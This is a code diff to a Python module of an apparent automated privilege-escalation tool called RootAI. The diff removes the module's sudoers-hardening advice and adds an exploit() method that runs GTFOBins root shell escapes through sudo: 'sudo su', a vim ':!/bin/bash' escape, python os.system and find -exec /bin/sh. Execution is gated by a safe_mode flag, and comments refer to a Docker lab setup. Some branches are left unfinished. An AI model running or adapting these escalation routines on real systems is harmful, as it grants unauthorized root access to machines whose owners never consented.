@@ -3,17 +3,25 @@ Sudo Misconfiguration Module for RootAI
 Technique #4: Sudo privileges abuse
 """
 
-from modules.linux.base import Module
+from modules.linux.base import LinuxModule 
 from utils.logger import Logger
 from core.executor import Executor
 from core.validator import Validator
 from typing import Dict, Any, List
 import re
 
-class SudoMisconfig(Module):
+class SudoMisconfig(LinuxModule):  # Inherit from LinuxModule
     def __init__(self, logger: Logger, executor: Executor, validator: Validator, config: Dict[str, Any], module_name: str, technique_id: int):
-        super().__init__(logger, executor, validator, config, module_name, 4,
-                        "Check for sudo misconfigurations and GTFOBins abuse")
+        # FIXED: Pass all required parameters to super()
+        super().__init__(
+            logger=logger,
+            executor=executor,
+            validator=validator,
+            config=config,
+            module_name=module_name,
+            technique_id=technique_id,
+            description="Check for sudo misconfigurations and GTFOBins abuse"
+        )
         
         # GTFOBins commands that are commonly exploitable
         self.gtfobins_high_risk = ["find", "less", "more", "nmap", "awk", "python", "perl", "ruby", "php"]
@@ -25,12 +33,16 @@ class SudoMisconfig(Module):
         """Check sudo privileges for current user"""
         self.logger.info("[SUDO] 🔍 Checking sudo privileges...")
         
-        # Use sudo -ll for more detailed output (requires sudo permission)
-        cmd = "sudo -ll 2>/dev/null || sudo -l 2>/dev/null"
+        # FIXED: Use list format for commands (more reliable)
+        cmd = ["sudo", "-l"]
         result = self.executor.run_command(cmd)
         
-        if result.get('returncode') != 0 or "not allowed to run sudo" in result.get('stderr', ''):
-            self.logger.info("[SUDO] No sudo access or password required")
+        # FIXED: Check returncode properly
+        if result.get('returncode', 1) != 0:
+            if "not allowed to run sudo" in result.get('stderr', ''):
+                self.logger.info("[SUDO] No sudo access or password required")
+            else:
+                self.logger.debug(f"[SUDO] Command failed: {result.get('stderr', 'Unknown error')}")
             return False
             
         if result.get('stdout'):
@@ -97,6 +109,22 @@ class SudoMisconfig(Module):
                 exploitable.append(finding)
                 self.logger.warning(f"[SUDO] ⚠️  HIGH: {cmd} - High-risk GTFOBins command")
         
+        # FIXED: Add vim detection (which is in your Docker setup)
+        for cmd in self.gtfobins_medium_risk:
+            if cmd in raw_output.lower():
+                # Check if vim has NOPASSWD (your specific case)
+                if cmd == "vim" and "NOPASSWD" in raw_output:
+                    finding = {
+                        'type': 'sudo_nopasswd_specific',
+                        'severity': 'high',
+                        'description': f'Can run {cmd} as root without password',
+                        'command': cmd,
+                        'exploit': f'{cmd} -c ":!/bin/bash"',
+                        'confidence': 'high'
+                    }
+                    exploitable.append(finding)
+                    self.logger.critical(f"[SUDO] 🚨 CRITICAL: NOPASSWD: {cmd} - Root access via shell escape")
+        
         return {
             'exploitable': exploitable,
             'entries_count': len(self.sudo_entries),
@@ -119,24 +147,110 @@ class SudoMisconfig(Module):
         
         return context
 
-    def recommend(self, findings: Dict[str, Any]) -> str:
-        """
-        Provide recommendations for mitigating risks found by this module.
-        """
-        if not findings or not findings.get("exploitable"):
-            return "No specific recommendations. Sudo configuration appears secure."
+    def recommend(self) -> Dict[str, Any]:  # FIXED: Changed signature to match base class
+        """Generate exploitation recommendations based on analysis"""
+        if not self.sudo_entries:
+            return {
+                'action': 'skip',
+                'reason': 'No sudo privileges found',
+                'safe_mode_allowed': True
+            }
+        
+        # Re-analyze to get current exploitable findings
+        analysis = self.analyze()
+        exploitable = analysis.get('exploitable', [])
+        
+        if not exploitable:
+            return {
+                'action': 'monitor',
+                'reason': 'No exploitable sudo misconfigurations',
+                'safe_mode_allowed': True
+            }
+        
+        # Find the highest severity finding
+        severity_order = {'critical': 3, 'high': 2, 'medium': 1, 'low': 0}
+        best_finding = max(exploitable, key=lambda x: severity_order.get(x.get('severity', 'low'), 0))
+        
+        return {
+            'action': 'exploit' if not self.config.get('safe_mode', True) else 'manual',
+            'target': best_finding.get('command', 'unknown'),
+            'technique': best_finding.get('exploit', 'Sudo privilege escalation'),
+            'confidence': best_finding.get('confidence', 'medium'),
+            'safe_mode_allowed': not self.config.get('safe_mode', True),
+            'details': f"Found: {best_finding.get('description')}"
+        }
 
-        recommendations = ["To mitigate sudo misconfiguration vulnerabilities:"]
-        for finding in findings["exploitable"]:
-            if finding['type'] == "sudo_nopasswd_all":
-                recommendations.append("- **CRITICAL:** Remove `NOPASSWD: ALL` from the sudoers file for this user. This grants full root access without a password. Restrict sudo privileges to only necessary commands and require a password.")
-            elif finding['type'] == "sudo_nopasswd_specific":
-                recommendations.append(f"- Review the `NOPASSWD` entry for command `{finding['command']}`. If possible, remove `NOPASSWD` or replace the command with its absolute path and ensure it cannot be abused (e.g., via GTFOBins). If the command is truly needed without a password, ensure it is a safe, sandboxed script.")
-            elif finding['type'] == "gtfobins_high_risk":
-                recommendations.append(f"- The command `{finding['command']}` is a known GTFOBin. If this command is allowed via sudo, ensure it is used with its absolute path and that its execution is strictly controlled to prevent privilege escalation. Refer to GTFOBins.github.io for specific exploitation techniques and mitigation strategies.")
+    def exploit(self) -> Dict[str, Any]:
+        """Attempt to exploit identified sudo misconfigurations if safe_mode is false."""
+        if self.config.get('safe_mode', True):
+            self.logger.info("[SUDO] Skipping exploitation: safe_mode is enabled")
+            return {'exploited': False, 'details': 'Safe mode enabled'}
         
-        recommendations.append("- Always use absolute paths for commands in the sudoers file to prevent PATH hijacking.")
-        recommendations.append("- Follow the principle of least privilege: grant only the minimum necessary sudo permissions.")
-        recommendations.append("- Regularly audit the `/etc/sudoers` file and `/etc/sudoers.d/` directory for unauthorized or insecure entries.")
+        # Get current findings
+        analysis = self.analyze()
+        exploitable = analysis.get('exploitable', [])
         
-        return "\n".join(recommendations)
+        if not exploitable:
+            self.logger.info("[SUDO] No exploitable sudo misconfigurations")
+            return {'exploited': False, 'details': 'No exploitable findings'}
+        
+        self.logger.info("[SUDO] 🚀 Attempting to exploit sudo misconfigurations...")
+        exploitation_results = []
+        
+        for finding in exploitable:
+            exploit_type = finding['type']
+            command = finding['command']
+            
+            self.logger.info(f"[SUDO] Attempting to exploit: {exploit_type} for command: {command}")
+            
+            if exploit_type == 'sudo_nopasswd_all':
+                # Try sudo su
+                self.logger.critical("[SUDO] 🚨 Attempting 'sudo su'...")
+                result = self.executor.run_command(["sudo", "su"], sudo=True)
+                if result.get('returncode') == 0:
+                    self.logger.critical("[SUDO] 🎉 Success with 'sudo su'!")
+                    exploitation_results.append({
+                        'type': exploit_type, 
+                        'command': command, 
+                        'success': True, 
+                        'output': result.get('stdout', '')
+                    })
+                    return {'exploited': True, 'details': exploitation_results}
+                
+            elif exploit_type == 'sudo_nopasswd_specific':
+                # Special handling for vim (your Docker setup)
+                if command == "vim" or command == "/usr/bin/vim":
+                    self.logger.critical(f"[SUDO] 🚨 Attempting vim shell escape...")
+                    # FIXED: Use list format
+                    result = self.executor.run_command(
+                        ["sudo", "vim", "-c", ":!/bin/bash", "-c", ":q!"],
+                        sudo=True
+                    )
+                    if result.get('returncode') == 0:
+                        self.logger.critical("[SUDO] 🎉 Vim exploit succeeded!")
+                        exploitation_results.append({
+                            'type': exploit_type, 
+                            'command': command, 
+                            'success': True,
+                            'output': result.get('stdout', '')
+                        })
+                        return {'exploited': True, 'details': exploitation_results}
+                
+                # Try generic GTFOBins for other commands
+                elif command == "python":
+                    result = self.executor.run_command(
+                        ["sudo", "python", "-c", "import os; os.system('/bin/bash')"],
+                        sudo=True
+                    )
+                    # Check result...
+                elif command == "find":
+                    result = self.executor.run_command(
+                        ["sudo", "find", ".", "-exec", "/bin/sh", ";", "-quit"],
+                        sudo=True
+                    )
+                    # Check result...
+        
+        return {
+            'exploited': any(r.get('success', False) for r in exploitation_results),
+            'details': exploitation_results
+        }
